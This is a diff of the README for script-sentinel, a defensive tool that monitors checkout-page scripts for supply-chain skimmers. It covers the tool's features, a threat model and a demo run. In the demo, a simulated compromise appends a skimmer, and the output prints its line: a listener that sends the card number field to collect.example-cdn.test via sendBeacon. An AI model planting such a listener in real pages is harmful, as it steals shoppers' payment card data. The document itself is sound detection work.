@@ -12,45 +12,84 @@ code runs on your checkout page with your users' trust. script-sentinel keeps an
 every script your pages load, pins what each one should look like, and tells you when one
 changes and whether the change looks like a skimmer.
 
-> **Status: in active development (day 13 of 14).** Scans fetch your pages, inventory every
-> script they load, download and hash every script body, keep a version history per script,
-> check `integrity` attributes the way a browser does, and snapshot each page's security
-> headers. Every script is approved (with a written justification), rejected or pending,
-> by hand or through origin, prefix and hash policies, and a vendor change sends a pinned
-> script back to review. Each scan compares every script with what it served last time:
-> new scripts and changed bodies become findings with a severity and a JS-aware token
-> diff that names the hosts the new code talks to. Skimmer heuristics read what the code
-> does (card fields read and sent to another host, wallet-address swaps, obfuscation,
-> injected scripts), see through `atob` and string-joining, and raise the severity; a
-> skimmer already running when monitoring starts is reported instead of becoming the
-> baseline. Decisions, status changes and the handling of findings land in a hash-chained
-> audit trail. A CSP report collector takes both browser report formats, drops noise and
-> other sites' pages, strips personal data from URLs and folds duplicates into counted
-> violation groups behind size and per-site rate limits. For volume, reports can be buffered
-> in process and written in batches, or published to Kafka and written by a consumer that
-> counts each report exactly once, and hourly rollups show what is being blocked and
-> whether it is new. A CSP builder suggests a policy whose script sources come only from
-> the approved inventory, decides every script on every page against the deployed
-> enforced and report-only policies (so it can tell you what switching to enforcement
-> would break), and turns it all into a rollout checklist. A worker runs each site's scans
-> on schedule (at most seven days apart), retries failures with backoff under PostgreSQL
-> advisory locks, and posts alerts from a transactional outbox to HMAC-signed webhooks,
-> as JSON or Slack messages. Sites can also have their pages rendered in headless Chromium,
-> so scripts that other scripts inject at runtime (tag managers, chat widgets, a skimmer's
-> second stage) and modules that other modules import join the inventory too, each with the
-> script that loaded it. Evidence exports turn all of it into what a PCI DSS 6.4.3 / 11.6.1
-> assessment asks for, in JSON and Markdown: weekly check coverage per payment page, the
-> inventory with justifications and hashes, findings and how they were handled, alerts,
-> pass/warn/fail checks, and the audit trail's head hash, with a digest that `sentinel
-> evidence verify` rechecks later against the file and the database. Findings can be
-> explained in plain language by a deterministic built-in explainer or, optionally, by an
-> LLM behind an OpenAI-compatible endpoint (a local model works); it is advisory and never
-> changes a severity. The REST API takes API keys with reader, operator and admin roles, and
-the audit trail records the key's name as the actor, so a client can't write someone else's
-name into it. Prometheus metrics, OpenTelemetry traces, a Docker image and a Compose stack
-(API, worker, PostgreSQL, optional Kafka and Jaeger) come with it, and CI runs an
-end-to-end test against that stack in which the vendor is compromised mid-run and a signed
-alert has to arrive. See [docs/PLAN.md](docs/PLAN.md) for the roadmap and [docs/PROGRESS.md](docs/PROGRESS.md) for the daily log.
+**What it does, in one pass:** scans fetch your pages (and optionally render them in headless
+Chromium), inventory every script a browser would run, and hash every body. Each script is
+approved with a written justification, rejected or pending, by hand or by policy, and a
+vendor change sends a pinned script back to review. Each change becomes a finding with a
+JS-aware token diff, the new hosts the code talks to, and skimmer heuristics (card fields
+read and sent elsewhere, wallet-address swaps, obfuscation, injected scripts). A worker runs
+scans on schedule and posts alerts to HMAC-signed webhooks from a transactional outbox. A
+CSP report collector deduplicates violation reports at volume (direct, buffered or through
+Kafka), and a CSP builder suggests and checks a policy built from the approved inventory.
+Evidence exports cover what a PCI DSS 6.4.3 / 11.6.1 assessment asks for, with a digest
+that can be rechecked against the hash-chained audit trail. The REST API takes API keys
+with roles, and the service ships Prometheus metrics, OpenTelemetry traces, a Docker image
+and a Compose stack that CI tests end to end.
+
+> **Status: complete.** Built in 14 daily milestones ([plan](docs/PLAN.md),
+> [daily log](docs/PROGRESS.md)). 1,299 tests run in CI on Python 3.12 and 3.13 against
+> SQLite, PostgreSQL 16 and Kafka, plus an end-to-end job against the Compose stack. The
+> [threat model](docs/THREAT_MODEL.md) says what it defends against and what it doesn't.
+
+## See it work
+
+A real run from a clean clone (SQLite, the synthetic shop in [`examples/`](examples)): take
+a baseline, authorize what the checkout runs, then compromise the "vendor" and scan again.
+Output trimmed where marked; the full walkthrough is in [Quick start](#quick-start).
+
+```console
+$ python examples/serve.py &        # the shop on 127.0.0.1:8000, its "CDN" on :8001
+$ uv run sentinel db upgrade
+database upgraded to head
+$ uv run sentinel sites add demo --origin http://127.0.0.1:8000 --ignore-robots
+added site demo: http://127.0.0.1:8000 (scan every 168h, robots.txt ignored)
+$ uv run sentinel pages add demo http://127.0.0.1:8000/index.html --label home
+added page http://127.0.0.1:8000/index.html
+$ uv run sentinel pages add demo http://127.0.0.1:8000/checkout.html --payment --label checkout
+added page http://127.0.0.1:8000/checkout.html (payment page)
+$ uv run sentinel scan run demo --fail-on-unauthorized | tail -4
+inventory: 7 scripts seen, 7 new
+authorization: 0 approved, 7 pending, 0 rejected
+bodies: 4 external fetched, 0 failed; 7 new versions, 0 scripts changed
+warning: payment pages run 6 scripts that are not approved (PCI DSS 6.4.3); review them with: sentinel scripts list demo
+$ uv run sentinel policies add demo --prefix http://127.0.0.1:8001/analytics/ \
+    -j 'Analytics tag; every new version needs a review'
+added policy 368d3fc1-6c53-41b2-ac6d-2ed6ed7d03d9: prefix policy http://127.0.0.1:8001/analytics/
+  pending -> approved: http://127.0.0.1:8001/analytics/v2/tag.js  (approved by prefix policy http://127.0.0.1:8001/analytics/, pinned to the first body seen)
+$ # ...an origin policy for first-party code and approvals for the PSP library and inline blocks
+$ uv run sentinel scan run demo --fail-on-unauthorized | tail -3
+inventory: 7 scripts seen, 0 new
+authorization: 7 approved, 0 pending, 0 rejected
+bodies: 4 external fetched, 0 failed; 0 new versions, 0 scripts changed
+$ cat skim.js >> examples/fixture-cdn/analytics/v2/tag.js     # the vendor is compromised
+$ uv run sentinel scan run demo --fail-on high | tail -4
+warning: payment pages run 1 scripts that are not approved (PCI DSS 6.4.3); review them with: sentinel scripts list demo
+findings: 1 (review with: sentinel findings show ID)
+  CRITICAL 1b730715-f205-4d41-8585-0b610666d430  Script changed: http://127.0.0.1:8001/analytics/v2/tag.js
+           the code changed; references new hosts: collect.example-cdn.test; reads payment card fields (cardnumber) and sends data to collect.example-cdn.test; watches form input (change) and sends data to collect.example-cdn.test; runs on a payment page
+$ echo $?
+5
+$ uv run sentinel findings explain 1b730715-f205-4d41-8585-0b610666d430 | tail -7
+  http://127.0.0.1:8001/analytics/v2/tag.js changed on a payment page. The new code reads payment card fields (cardnumber) and sends data to collect.example-cdn.test.
+  - HIGH: Reads payment card fields (cardnumber) and sends data to collect.example-cdn.test.
+  - HIGH: Watches form input (change) and sends data to collect.example-cdn.test.
+  - New hosts referenced: collect.example-cdn.test.
+  - Size went from 209 to 378 bytes (+169).
+  - Added near line 6: document.addEventListener("change", function(e) { if(e.target.name === "cardnumber") navigator.sendBeacon("https://collect.example-cdn.test/c", e.target.value)…
+  Next: Treat this as a possible skimmer until shown otherwise. Compare the code with the vendor's published release or ask the vendor; if the change can't be explained, remove or block the script from the payment pages (reject it, or pin the last good version with SRI) and start incident response. Resolve the finding with a note saying what you found.
+$ uv run sentinel audit verify demo
+audit trail of demo is intact: 17 events, head 22bd71cd6e1ce5d3cbffef4d338753d5936fa4f66aedf49857b4dd4ec8d447fc
+$ uv run sentinel evidence export demo --days 1 -o evidence.json --fail-on-gaps
+wrote json evidence for demo (2026-12-03 to 2026-12-04) to evidence.json: 7 pass, 1 warn, 2 fail; digest 56b0134f9c500243bee1de7d437f3424b4f778116a9666e5f3147b57f170eaaf
+$ echo $?
+7
+$ uv run sentinel evidence verify evidence.json --against-db
+evidence.json: digest verified and the database still holds its audit head (demo, 7 pass, 1 warn, 2 fail)
+```
+
+The evidence checks point at the gaps this demo really has: the changed tag is not
+approved and the critical finding is still open (both `fail`), and no webhook would have
+alerted anyone (`warn`).
 
 ## Why
 
@@ -89,9 +128,30 @@ alert has to arrive. See [docs/PLAN.md](docs/PLAN.md) for the roadmap and [docs/
 | Explanations | `sentinel findings explain` (and `POST /v1/findings/{id}/explain`) puts a finding into a summary, specific observations and a next step. The built-in explainer is deterministic and offline; an optional LLM explainer calls any OpenAI-compatible chat endpoint with only the finding's stored evidence, as untrusted data, and must answer with a capped JSON object; if it fails, the built-in explanation comes back with the reason. Explanations are stored per finding and explainer, with the SHA-256 of what the explainer was given, and go into evidence exports. Advisory: severities and verdicts come from the rules | ✅ day 12 |
 | API keys | `Authorization: Bearer` keys issued with `sentinel keys create` (shown once; only a SHA-256 is stored, checked in constant time), with an optional expiry and revocation. Roles: `reader` reads everything except webhook URLs, `operator` also runs scans and schedules, triages findings and tests webhooks, `admin` also changes sites, pages, decisions, policies and webhooks. The audit trail's actor is the key's name. The CSP collector, probes and `/metrics` stay open; a test walks every route to keep it that way, and the OpenAPI document declares the scheme | ✅ day 13 |
 | Observability | Prometheus metrics on the API (`/metrics`) and the worker (`--metrics-port`): requests by route template and status, latency, auth failures by reason, scans, scan duration, findings by kind and severity, CSP reports by outcome, buffer and queue gauges, webhook attempts, worker ticks. No label names a site, a URL or a key. OpenTelemetry traces (optional `otel` extra, OTLP or console): FastAPI's server spans continue an incoming `traceparent`, and scans, page fetches and renders, webhook deliveries and explanations get spans of their own; trace context is never sent to scanned sites or webhooks | ✅ day 13 |
+| Address guard | `SENTINEL_BLOCK_PRIVATE_ADDRESSES` refuses script downloads off a site's own origins, and webhook deliveries, to private, loopback, link-local and other non-public addresses (IPv4 hidden in IPv6 included). Checked in the connection itself, so DNS rebinding can't get around it; CIDR exceptions with `SENTINEL_PRIVATE_ADDRESS_ALLOWLIST`; on by default in the Compose stack | ✅ day 14 |
 | Deploy | A non-root Docker image for the API, worker and CLI, and a Compose stack: PostgreSQL, a one-shot migration, the API with a readiness health check and the worker, plus `kafka` (broker and consumer) and `tracing` (Jaeger) profiles. CI's end-to-end job builds it, issues keys, lets the worker baseline the fixture shop, compromises the vendor's tag, and checks the signed alert, the metrics and the traces | ✅ day 13 |
 
-## Architecture
+## How it works
+
+Three loops share one PostgreSQL database:
+
+1. **Scan and judge.** The worker (or `scan run`, or the API) fetches each registered page,
+   finds every script a browser would run, optionally renders the page to catch scripts
+   injected at runtime, and downloads and hashes every body. Each body is compared with what
+   the script served last time; a change becomes a finding with a token diff, new hosts and
+   the skimmer heuristics' verdicts. Each script's status is derived from decisions and
+   policies, and every status change lands in the hash-chained audit trail.
+2. **Alert.** A scan's findings are written to an outbox in the scan's own transaction. The
+   dispatcher claims deliveries with `SKIP LOCKED` and a lease, signs them, and posts them to
+   webhooks with retries, so an alert is never lost and never sent for a scan that didn't
+   commit.
+3. **Listen to browsers.** The CSP collector takes violation reports from real users'
+   browsers, strips personal data, and folds them into counted groups and hourly rollups,
+   directly, through an in-process buffer or through Kafka. The CSP builder turns the
+   approved inventory and those reports into a policy and a rollout checklist.
+
+Everything recorded feeds the evidence export, which a digest and the audit trail's head
+make checkable later.
 
 ```mermaid
 flowchart LR
@@ -129,7 +189,54 @@ flowchart LR
     explainer --> evidence
 ```
 
-The data model today:
+What happens when a vendor's script is compromised between two scheduled scans:
+
+```mermaid
+sequenceDiagram
+    autonumber
+    participant W as Worker
+    participant DB as PostgreSQL
+    participant S as Scanner
+    participant P as Shop pages
+    participant V as Vendor CDN
+    participant D as Dispatcher
+    participant H as Webhook receiver
+    W->>DB: due sites (next_run_at ≤ now)
+    W->>DB: pg_try_advisory_lock(site)
+    W->>S: scan the site
+    S->>P: GET each page (allowlisted origins only, redirects checked)
+    S->>V: GET each script once (address guard off the site's origins)
+    Note over S: hash bodies (SHA-384, normalized)<br/>diff against the last bodies<br/>run the skimmer heuristics
+    S->>DB: one transaction: scan, snapshots, versions,<br/>statuses, audit events, findings, outbox event + deliveries
+    W->>DB: schedule the next run, unlock
+    D->>DB: claim due deliveries (FOR UPDATE SKIP LOCKED, lease)
+    D->>H: POST, signed (webhook-id, webhook-timestamp, webhook-signature)
+    alt 2xx
+        D->>DB: delivered (only if the lease still matches)
+    else error, timeout or 503 with Retry-After
+        D->>DB: retry later with backoff, failed after max attempts
+    end
+```
+
+Who may do what through the API:
+
+```mermaid
+flowchart LR
+    browser["Browsers"] -- "CSP reports (no key)" --> collector["/v1/reports/csp/{site}<br/>size caps · rate limit · PII stripped"]
+    prom["Prometheus"] -- "no key" --> metrics["/metrics · /healthz · /readyz"]
+    client["API client"] -- "Bearer sst_…" --> auth{"key valid?<br/>SHA-256, constant time<br/>not revoked or expired"}
+    auth -- no --> e401["401"]
+    auth -- yes --> role{"role ≥ route's role?"}
+    role -- no --> e403["403"]
+    role -- "reader" --> reads["GET inventory, findings,<br/>scans, CSP, evidence"]
+    role -- "operator" --> ops["scans, schedules, triage,<br/>explanations, webhook tests"]
+    role -- "admin" --> admin["sites, pages, decisions,<br/>policies, webhooks"]
+    ops --> actor["audit actor = the key's name"]
+    admin --> actor
+```
+
+<details>
+<summary>The data model (entity-relationship diagram)</summary>
 
 ```mermaid
 erDiagram
@@ -306,7 +413,9 @@ erDiagram
     }
 ```
 
-Design notes:
+</details>
+
+### Design notes
 
 - **Only listed origins are scanned.** A page can't be registered unless its origin is on the
   site's allowlist, and an origin can't be removed while pages use it.
@@ -517,6 +626,17 @@ Design notes:
   each scan is its own trace (scan → fetch pages → fetch scripts → record), and so is each
   batch of webhook deliveries. Span attributes name sites, routes and outcomes, never page
   bodies, tokens, or webhook URLs (a Slack webhook URL is itself a credential).
+- **Scripts and webhooks can't be pointed at the inside of your network.** A page decides
+  which script URLs get downloaded and a webhook's URL decides where alerts go, so either
+  could aim at a cloud metadata service or an internal host. With
+  `SENTINEL_BLOCK_PRIVATE_ADDRESSES` on (the Compose stack's default), connections to
+  private, loopback, link-local, carrier-grade NAT, multicast and reserved addresses are
+  refused, including IPv4 addresses hidden in IPv6 (mapped, NAT64, 6to4, Teredo). The check
+  is in the connection: the host is resolved once, every address must pass, and the socket
+  connects to the address that was checked, so DNS rebinding can't swap in another one; TLS
+  still verifies the certificate against the URL's host name. Pages and scripts on a site's
+  own allowed origins are exempt (the operator listed them), but a redirect off them isn't.
+  `SENTINEL_PRIVATE_ADDRESS_ALLOWLIST` lists exceptions as CIDRs.
 - **Portable schema.** Enums are `VARCHAR` + `CHECK`, JSON is `JSONB` on PostgreSQL, and
   timestamps are timezone-aware UTC on both PostgreSQL and SQLite. A test asserts the ORM
   models and the hand-written migrations match. SQLite migrations run with foreign keys
@@ -539,7 +659,9 @@ curl -H "Authorization: Bearer sst_..." localhost:8080/v1/sites
 `SENTINEL_CSP_INGEST_MODE=kafka docker compose --profile kafka up -d` adds a broker and the
 report consumer; `SENTINEL_OTEL_EXPORTER=otlp docker compose --profile tracing up -d` adds
 Jaeger on `localhost:16686` and sends it the API's and the worker's traces. The worker's
-metrics are on `localhost:9464/metrics`. [`scripts/e2e.sh`](scripts/e2e.sh) is the
+metrics are on `localhost:9464/metrics`. The stack turns the address guard on
+(`SENTINEL_BLOCK_PRIVATE_ADDRESSES=true`); if your sites load scripts from, or your
+webhooks live on, a private network, list it in `SENTINEL_PRIVATE_ADDRESS_ALLOWLIST`. [`scripts/e2e.sh`](scripts/e2e.sh) is the
 end-to-end test CI runs against this stack (it needs Docker, curl and jq).
 
 ### From source
@@ -1746,6 +1868,8 @@ through the API runs inside the request; scheduled scans run in `sentinel worker
 | `SENTINEL_MAX_PAGE_BYTES` | `2097152` | Larger pages are reported as `too_large` instead of parsed |
 | `SENTINEL_MAX_SCRIPT_BYTES` | `5242880` | Larger external scripts are reported as `too_large` instead of hashed |
 | `SENTINEL_MAX_REDIRECTS` | `5` | Redirect hops per page or script |
+| `SENTINEL_BLOCK_PRIVATE_ADDRESSES` | `false` | Refuse script downloads off a site's own origins, and webhook deliveries, to private, loopback, link-local and other non-public addresses. Off so the local demo works; `true` in `compose.yaml`; turn it on in production |
+| `SENTINEL_PRIVATE_ADDRESS_ALLOWLIST` | none | Comma-separated CIDRs (or addresses) that stay reachable with the guard on, e.g. an internal webhook receiver's network |
 | `SENTINEL_SCAN_CONCURRENCY` | `4` | Pages fetched at once during a scan |
 | `SENTINEL_CSP_MAX_BODY_BYTES` | `65536` | Larger report requests get `413` (1 KiB to 1 MiB) |
 | `SENTINEL_CSP_MAX_REPORTS_PER_REQUEST` | `100` | Reports read from one batch; the rest are dropped as `batch_limit` |
@@ -1901,6 +2025,8 @@ src/script_sentinel/
   api/auth.py       the per-route role dependencies and the actor rule
   metrics.py        Prometheus metrics (bounded labels) and the ingest gauges
   telemetry.py      OpenTelemetry setup and the tracer the code uses
+  netguard.py       the address guard: non-public address rules, a resolving network
+                    backend that connects only to checked addresses
 examples/
   serve.py          serves the fixture shop and its CDN on two local origins
   fixture-site/     synthetic shop for the quick start and CI
@@ -1914,8 +2040,48 @@ compose.yaml        PostgreSQL, migrations, API, worker; kafka and tracing profi
 compose.e2e.yaml    the e2e extras: the fixture shop and a webhook receiver
 tests/              pytest suite (SQLite always, PostgreSQL when configured)
   fixtures/heuristics/  synthetic skimmer and benign corpus with expected verdicts
-docs/               PLAN.md and PROGRESS.md
+docs/               PLAN.md, PROGRESS.md and THREAT_MODEL.md
 ```
+
+## Threat model and limitations
+
+script-sentinel is a detective control: it notices that a script changed or looks like a
+skimmer, and keeps the evidence that you were watching. Stopping a script from running is
+the job of an enforced CSP and SRI, which the CSP builder helps you get to.
+[docs/THREAT_MODEL.md](docs/THREAT_MODEL.md) goes through the assets, the adversaries (a
+compromised vendor first), the trust boundaries and each mitigation. The limits worth
+knowing before you rely on it:
+
+- **Between scans you are blind.** A change that goes live and is reverted between two scans
+  is missed; the CSP collector shows what browsers blocked in the meantime.
+- **The heuristics are static analysis.** They can be evaded by someone who reads them, and
+  they don't follow data through functions. A verdict says where to look; a person decides.
+- **One vantage point.** Bodies are downloaded from where the service runs, so a vendor that
+  serves the scanner a clean copy (cloaking) isn't caught yet.
+- **Only what it is pointed at.** Unregistered pages, iframes (including a PSP's), inline
+  event handlers and code that waits for user interaction are outside the inventory.
+- **Database write access is powerful.** The hash-chained trail and the head hash in each
+  export catch edits after the fact, but someone who can rewrite the database and every
+  stored export can rewrite history. Webhook secrets are stored in plain text.
+- **Keys are bearer tokens** with roles but no per-site scope, and failed attempts are
+  counted, not rate-limited. The CSP rate limit is per API process.
+- **The address guard is opt-in outside Compose,** and it doesn't cover the headless
+  browser's own subresource requests.
+
+## What I'd do next
+
+- **Sign evidence exports** with a key the database administrators don't hold (Ed25519, or
+  Sigstore), so a rewritten database can't be passed off with a matching export.
+- **Catch cloaking:** compare the hashes of the bodies the headless browser received with
+  the fetcher's, and fetch from more than one network location.
+- **Encrypt webhook secrets at rest** with an envelope key from the environment or a KMS.
+- **Scope keys to sites** and rate-limit failed authentication; add OIDC for people.
+- **A shared rate limit** for the CSP collector (PostgreSQL or Redis), so replicas share one
+  budget.
+- **Guard the renderer's traffic** through Playwright request interception, and check
+  webhook URLs when they are registered, not only when delivered.
+- **A small triage UI** over the API: the inventory, pending approvals, findings with their
+  diffs, and the evidence report.
 
 ## License
 
